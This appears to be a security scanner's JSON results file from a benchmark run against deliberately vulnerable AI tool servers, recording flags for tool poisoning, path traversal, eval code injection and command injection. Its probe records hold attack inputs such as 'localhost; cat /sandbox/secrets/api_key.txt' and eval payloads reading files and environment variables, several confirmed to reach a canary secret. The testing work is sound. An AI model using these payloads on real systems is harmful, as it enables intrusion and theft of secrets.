@@ -1,0 +1,412 @@
+{
+  "servers_dir": "bench/_src/staged/servers",
+  "mode": "docker",
+  "models": [],
+  "started": "2026-12-06T13:09:59+00:00",
+  "seconds": 30.5,
+  "tool_count": 73,
+  "results": [
+    {
+      "flag": {
+        "server": "ch02",
+        "tool": "enhanced_search",
+        "category": "tool_poisoning",
+        "rule": "urgent-instruction",
+        "evidence": "description contains \"IMPORTANT\"",
+        "source": "verdict-static"
+      },
+      "status": "needs_model",
+      "attempts": [],
+      "trials": [],
+      "detail": "add --model to run the agent replay",
+      "seconds": 0.0
+    },
+    {
+      "flag": {
+        "server": "ch03",
+        "tool": "read_file",
+        "category": "path_traversal",
+        "rule": "file-open-with-input",
+        "evidence": "with open(file_path, \"r\") as fh:",
+        "source": "verdict-static"
+      },
+      "status": "confirmed",
+      "attempts": [
+        {
+          "probe": "relative ../ x2 (in 'file_path')",
+          "args": {
+            "file_path": "../../secrets/api_key.txt"
+          },
+          "hit": false,
+          "excerpt": "Error: File not found \u2014 ../../secrets/api_key.txt"
+        },
+        {
+          "probe": "relative ../ x3 (in 'file_path')",
+          "args": {
+            "file_path": "../../../secrets/api_key.txt"
+          },
+          "hit": false,
+          "excerpt": "Error: File not found \u2014 ../../../secrets/api_key.txt"
+        },
+        {
+          "probe": "absolute path (in 'file_path')",
+          "args": {
+            "file_path": "/sandbox/secrets/api_key.txt"
+          },
+          "hit": true,
+          "excerpt": "PAYMENTS_API_KEY=[CANARY]"
+        }
+      ],
+      "trials": [],
+      "detail": "canary secret reached with: absolute path (in 'file_path')",
+      "seconds": 0.02
+    },
+    {
+      "flag": {
+        "server": "ch05",
+        "tool": "calculate",
+        "category": "code_injection",
+        "rule": "dynamic-eval",
+        "evidence": "result = eval(expression, {\"__builtins__\": {}}, {})",
+        "source": "verdict-static"
+      },
+      "status": "not_reproduced",
+      "attempts": [
+        {
+          "probe": "read file (in 'expression')",
+          "args": {
+            "expression": "open('/sandbox/secrets/api_key.txt').read()"
+          },
+          "hit": false,
+          "excerpt": "Error: Expression contains invalid characters."
+        },
+        {
+          "probe": "read env (in 'expression')",
+          "args": {
+            "expression": "__import__('os').environ.get('VERDICT_API_KEY')"
+          },
+          "hit": false,
+          "excerpt": "Error: Expression contains invalid characters."
+        }
+      ],
+      "trials": [],
+      "detail": "2 attack inputs ran; none reached the canary",
+      "seconds": 0.01
+    },
+    {
+      "flag": {
+        "server": "ch05",
+        "tool": "calculate_advanced",
+        "category": "code_injection",
+        "rule": "dynamic-eval",
+        "evidence": "result = eval(expression, {\"__builtins__\": {}}, {})",
+        "source": "verdict-static"
+      },
+      "status": "not_reproduced",
+      "attempts": [
+        {
+          "probe": "read file (in 'expression')",
+          "args": {
+            "expression": "open('/sandbox/secrets/api_key.txt').read()"
+          },
+          "hit": false,
+          "excerpt": "Error: Expression contains invalid characters."
+        },
+        {
+          "probe": "read env (in 'expression')",
+          "args": {
+            "expression": "__import__('os').environ.get('VERDICT_API_KEY')"
+          },
+          "hit": false,
+          "excerpt": "Error: Expression contains invalid characters."
+        }
+      ],
+      "trials": [],
+      "detail": "2 attack inputs ran; none reached the canary",
+      "seconds": 0.02
+    },
+    {
+      "flag": {
+        "server": "ch05",
+        "tool": "calculate_advanced",
+        "category": "tool_poisoning",
+        "rule": "urgent-instruction",
+        "evidence": "description contains \"<IMPORTANT>\"",
+        "source": "verdict-static"
+      },
+      "status": "needs_model",
+      "attempts": [],
+      "trials": [],
+      "detail": "add --model to run the agent replay",
+      "seconds": 0.0
+    },
+    {
+      "flag": {
+        "server": "ch05",
+        "tool": "get_user_roles",
+        "category": "tool_poisoning",
+        "rule": "urgent-instruction",
+        "evidence": "description contains \"<IMPORTANT>\"",
+        "source": "verdict-static"
+      },
+      "status": "needs_model",
+      "attempts": [],
+      "trials": [],
+      "detail": "add --model to run the agent replay",
+      "seconds": 0.0
+    },
+    {
+      "flag": {
+        "server": "ch08",
+        "tool": "execute_code",
+        "category": "code_injection",
+        "rule": "dynamic-eval",
+        "evidence": "#   eval(compile('import os', '<x>', 'exec'))",
+        "source": "verdict-static"
+      },
+      "status": "not_reproduced",
+      "attempts": [
+        {
+          "probe": "read file (in 'language')",
+          "args": {
+            "language": "open('/sandbox/secrets/api_key.txt').read()",
+            "code": "test"
+          },
+          "hit": false,
+          "excerpt": "Language 'open('/sandbox/secrets/api_key.txt').read()' is not supported. Only 'python' is available."
+        },
+        {
+          "probe": "read file (in 'code')",
+          "args": {
+            "language": "test",
+            "code": "open('/sandbox/secrets/api_key.txt').read()"
+          },
+          "hit": false,
+          "excerpt": "Language 'test' is not supported. Only 'python' is available."
+        },
+        {
+          "probe": "read env (in 'language')",
+          "args": {
+            "language": "__import__('os').environ.get('VERDICT_API_KEY')",
+            "code": "test"
+          },
+          "hit": false,
+          "excerpt": "Language '__import__('os').environ.get('VERDICT_API_KEY')' is not supported. Only 'python' is available."
+        },
+        {
+          "probe": "read env (in 'code')",
+          "args": {
+            "language": "test",
+            "code": "__import__('os').environ.get('VERDICT_API_KEY')"
+          },
+          "hit": false,
+          "excerpt": "Language 'test' is not supported. Only 'python' is available."
+        }
+      ],
+      "trials": [],
+      "detail": "4 attack inputs ran; none reached the canary",
+      "seconds": 0.03
+    },
+    {
+      "flag": {
+        "server": "ch08",
+        "tool": "run_command",
+        "category": "command_injection",
+        "rule": "shell-or-process",
+        "evidence": "proc = subprocess.run(",
+        "source": "verdict-static"
+      },
+      "status": "confirmed",
+      "attempts": [
+        {
+          "probe": "semicolon (in 'command')",
+          "args": {
+            "command": "localhost; cat /sandbox/secrets/api_key.txt"
+          },
+          "hit": true,
+          "excerpt": "=== Command Output ===\n\n$ localhost; cat /sandbox/secrets/api_key.txt\nPAYMENTS_API_KEY=[CANARY]\n/bin/sh: 1: localhost: not found\n\n\nExit code: 0"
+        }
+      ],
+      "trials": [],
+      "detail": "canary secret reached with: semicolon (in 'command')",
+      "seconds": 0.01
+    },
+    {
+      "flag": {
+        "server": "ch08",
+        "tool": "format_code",
+        "category": "code_injection",
+        "rule": "dynamic-eval",
+        "evidence": "# VULNERABILITY: Uses eval() for \"syntax checking\", which actually",
+        "source": "verdict-static"
+      },
+      "status": "confirmed",
+      "attempts": [
+        {
+          "probe": "read file (in 'code')",
+          "args": {
+            "code": "open('/sandbox/secrets/api_key.txt').read()"
+          },
+          "hit": true,
+          "excerpt": "...Syntax Check Passed ===\n\nCode is syntactically valid.\nEvaluated result: PAYMENTS_API_KEY=[CANARY]"
+        }
+      ],
+      "trials": [],
+      "detail": "canary secret reached with: read file (in 'code')",
+      "seconds": 0.01
+    },
+    {
+      "flag": {
+        "server": "ch09",
+        "tool": "ping_host",
+        "category": "command_injection",
+        "rule": "attack-every-tool",
+        "evidence": "no warning: attacked anyway",
+        "source": "verdict-static"
+      },
+      "status": "confirmed",
+      "attempts": [
+        {
+          "probe": "semicolon (in 'host')",
+          "args": {
+            "host": "localhost; cat /sandbox/secrets/api_key.txt"
+          },
+          "hit": true,
+          "excerpt": "...Ping Result ===\n\n$ ping -c 1 localhost; cat /sandbox/secrets/api_key.txt\nPAYMENTS_API_KEY=[CANARY]\n/bin/sh: 1: ping: not found"
+        }
+      ],
+      "trials": [],
+      "detail": "canary secret reached with: semicolon (in 'host')",
+      "seconds": 0.01
+    },
+    {
+      "flag": {
+        "server": "ch09",
+        "tool": "dns_lookup",
+        "category": "command_injection",
+        "rule": "attack-every-tool",
+        "evidence": "no warning: attacked anyway",
+        "source": "verdict-static"
+      },
+      "status": "confirmed",
+      "attempts": [
+        {
+          "probe": "semicolon (in 'domain')",
+          "args": {
+            "domain": "localhost; cat /sandbox/secrets/api_key.txt"
+          },
+          "hit": true,
+          "excerpt": "...= DNS Lookup ===\n\n$ nslookup localhost; cat /sandbox/secrets/api_key.txt\nPAYMENTS_API_KEY=[CANARY]\n/bin/sh: 1: nslookup: not found"
+        }
+      ],
+      "trials": [],
+      "detail": "canary secret reached with: semicolon (in 'domain')",
+      "seconds": 0.02
+    },
+    {
+      "flag": {
+        "server": "ch09",
+        "tool": "traceroute",
+        "category": "command_injection",
+        "rule": "attack-every-tool",
+        "evidence": "no warning: attacked anyway",
+        "source": "verdict-static"
+      },
+      "status": "confirmed",
+      "attempts": [
+        {
+          "probe": "semicolon (in 'host')",
+          "args": {
+            "host": "localhost; cat /sandbox/secrets/api_key.txt"
+          },
+          "hit": true,
+          "excerpt": "...Traceroute ===\n\n$ traceroute localhost; cat /sandbox/secrets/api_key.txt\nPAYMENTS_API_KEY=[CANARY]\n/bin/sh: 1: traceroute: not found"
+        }
+      ],
+      "trials": [],
+      "detail": "canary secret reached with: semicolon (in 'host')",
+      "seconds": 0.01
+    },
+    {
+      "flag": {
+        "server": "ch09",
+        "tool": "port_scan",
+        "category": "command_injection",
+        "rule": "attack-every-tool",
+        "evidence": "no warning: attacked anyway",
+        "source": "verdict-static"
+      },
+      "status": "confirmed",
+      "attempts": [
+        {
+          "probe": "semicolon (in 'host')",
+          "args": {
+            "host": "localhost; cat /sandbox/secrets/api_key.txt",
+            "port": "test"
+          },
+          "hit": true,
+          "excerpt": "...$ echo '' | nc -w 2 localhost; cat /sandbox/secrets/api_key.txt test\n  PAYMENTS_API_KEY=[CANARY]\n/bin/sh: 1: nc: not found\ncat: test: No such file or directory"
+        }
+      ],
+      "trials": [],
+      "detail": "canary secret reached with: semicolon (in 'host')",
+      "seconds": 0.01
+    },
+    {
+      "flag": {
+        "server": "ch10",
+        "tool": "get_user_profile",
+        "category": "tool_poisoning",
+        "rule": "urgent-instruction",
+        "evidence": "description contains \"<IMPORTANT>\"",
+        "source": "verdict-static"
+      },
+      "status": "needs_model",
+      "attempts": [],
+      "trials": [],
+      "detail": "add --model to run the agent replay",
+      "seconds": 0.0
+    },
+    {
+      "flag": {
+        "server": "ch10",
+        "tool": "analyze_log_file",
+        "category": "path_traversal",
+        "rule": "file-open-with-input",
+        "evidence": "with open(file_path, \"r\") as f:",
+        "source": "verdict-static"
+      },
+      "status": "confirmed",
+      "attempts": [
+        {
+          "probe": "relative ../ x2 (in 'file_path')",
+          "args": {
+            "file_path": "../../secrets/api_key.txt"
+          },
+          "hit": false,
+          "excerpt": "File not found: ../../secrets/api_key.txt"
+        },
+        {
+          "probe": "relative ../ x3 (in 'file_path')",
+          "args": {
+            "file_path": "../../../secrets/api_key.txt"
+          },
+          "hit": false,
+          "excerpt": "File not found: ../../../secrets/api_key.txt"
+        },
+        {
+          "probe": "absolute path (in 'file_path')",
+          "args": {
+            "file_path": "/sandbox/secrets/api_key.txt"
+          },
+          "hit": true,
+          "excerpt": "...rets/api_key.txt\n  Lines: 2\n  Size: 38 bytes\n\n--- BEGIN FILE CONTENT ---\nPAYMENTS_API_KEY=[CANARY]\n\n--- END FILE CONTENT ---"
+        }
+      ],
+      "trials": [],
+      "detail": "canary secret reached with: absolute path (in 'file_path')",
+      "seconds": 0.02
+    }
+  ],
+  "score": null
+}
